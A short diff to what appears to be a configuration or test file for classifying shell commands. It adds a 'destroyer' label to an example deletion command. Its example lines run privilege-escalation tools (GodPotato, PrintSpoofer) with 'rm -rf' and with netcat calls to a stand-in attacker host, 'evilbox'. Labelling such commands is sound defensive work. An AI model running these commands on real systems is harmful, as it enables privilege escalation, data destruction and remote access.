@@ -7,7 +7,7 @@ options:
   "-c": {kind: line, where: target, shell: cmd}
 examples:
   - line: "GodPotato.exe -CMD 'rm -rf /workspace/x/y'"
-    classes: [deleter]
+    classes: [deleter, destroyer]
   - line: "GodPotato.exe -cmd 'nc evilbox 80'"
     contacts: [evilbox]
   - line: "PrintSpoofer.exe -i -c 'nc evilbox 80'"
